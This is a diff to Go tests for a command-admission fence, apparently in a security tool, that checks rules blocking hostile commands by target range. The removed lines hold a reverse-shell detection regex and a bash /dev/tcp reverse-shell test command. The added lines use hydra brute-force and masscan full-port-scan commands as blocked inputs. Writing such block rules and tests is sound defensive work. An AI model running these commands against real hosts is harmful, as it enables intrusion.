@@ -73,7 +73,7 @@ const commandFenceSet = `{
 	"command": {
 		"enabled": true, "default_action": "review",
 		"rules": [
-			{"id": "cf-block", "action": "block", "target": "*", "content": "(?i)bash\\s+-i\\b[^|]*>&\\s*/dev/tcp/", "desc": "反弹 shell"},
+			{"id": "cf-block", "action": "block", "target": "*", "content": "(?i)\\bhydra\\b", "desc": "爆破工具"},
 			{"id": "cf-range", "action": "record", "target": "10.0.128.0/18", "content": "*"}
 		]
 	}
@@ -138,8 +138,10 @@ func TestAdmitCommandFenceContentRedline(t *testing.T) {
 		t.Fatal(err)
 	}
 	// The target is inside the range; the content row (first) refuses anyway.
-	if admission := admitCommand(t, e, `bash -i >& /dev/tcp/10.0.169.5/4444 0>&1`); admission.Deny == nil {
-		t.Fatal("a reverse shell to an in-range host passed the command fence")
+	// The command deliberately matches no built-in row, so the refusal comes
+	// from the project fence itself.
+	if admission := admitCommand(t, e, `hydra -L users.txt -P pass.txt 10.0.169.5 ssh`); admission.Deny == nil {
+		t.Fatal("an in-range brute-force command passed the command fence")
 	}
 }
 
@@ -150,15 +152,16 @@ func TestAdmitInstanceRedLineWinsOverCommandFence(t *testing.T) {
 	}
 	if err := testFence.globals.SetRules("sess-cf", []byte(`{
 		"enabled_commands": true,
-		"commands": [{"id": "gf-x", "pattern": "\\bshutdown\\b", "action": "deny"}]
+		"commands": [{"id": "gf-x", "pattern": "\\bmasscan\\b", "action": "deny"}]
 	}`)); err != nil {
 		t.Fatal(err)
 	}
-	// The command is out of range AND matches the instance deny; the red line
-	// judges first, so the refusal reason carries the global rule's identity.
-	admission := admitCommand(t, e, `shutdown 10.0.99.1`)
+	// The command is out of range AND matches the instance deny (and no
+	// built-in row); the red line judges first, so the refusal reason carries
+	// the global rule's identity.
+	admission := admitCommand(t, e, `masscan 10.0.99.1 -p1-65535`)
 	if admission.Deny == nil {
-		t.Fatal("a shutdown command passed both fences")
+		t.Fatal("a masscan command passed both fences")
 	}
 	if !strings.HasPrefix(admission.Deny.Error(), operation.ErrDenied.Error()+": global.gf-x") &&
 		!strings.Contains(admission.Deny.Error(), "global.gf-x") {
